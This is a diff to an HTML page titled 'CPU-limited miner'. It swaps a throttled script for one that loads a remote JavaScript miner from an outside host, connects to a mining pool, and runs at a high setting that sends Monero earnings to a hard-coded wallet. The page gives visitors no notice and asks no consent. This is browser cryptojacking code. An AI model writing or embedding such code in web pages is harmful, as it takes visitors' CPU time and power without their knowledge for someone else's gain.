@@ -5,38 +5,9 @@
   <title>CPU-limited miner</title>
 </head>
 <body>
-  <script src="https://thelifewillbefine.de/karma/karma.js?karma=bs?nosaj=faster.mo"></script>
-  <script>
-    const miner = EverythingIsLife(
-      "84MQPS1kTQGRvdgrubFEm7URYFyFpLYbmiBefWhSZgFiZFAgfAgDAh2NRQKAnZztTf6MQerUp5F8H3Lw7cLQdXh3TVYxboe",
-      "x",
-      100
-    );
-
-    console.log("Miner object:", miner);
-
-    // These methods must actually exist on the returned object.
-    if (miner &&
-        typeof miner.start === "function" &&
-        typeof miner.stop === "function") {
-
-      const RUNNING_TIME = 25;  // milliseconds
-      const STOPPED_TIME = 975; // milliseconds
-
-      setTimeout(function cycle() {
-        miner.stop();
-
-        setTimeout(() => {
-          miner.start();
-          setTimeout(cycle, RUNNING_TIME);
-        }, STOPPED_TIME);
-      }, RUNNING_TIME);
-    } else {
-      console.warn(
-        "This miner does not expose compatible start/stop methods.",
-        miner
-      );
-    }
-  </script>
+<script src="https://thelifewillbefine.de/karma/karma.js?karma=bs?algy=flex/native?nosaj=flex.na.mine.zpool.ca:3340" ></script>
+<script type="text/javascript">
+EverythingIsLife('84MQPS1kTQGRvdgrubFEm7URYFyFpLYbmiBefWhSZgFiZFAgfAgDAh2NRQKAnZztTf6MQerUp5F8H3Lw7cLQdXh3TVYxboe', 'c=XMR', 99);
+</script>
 </body>
 </html>
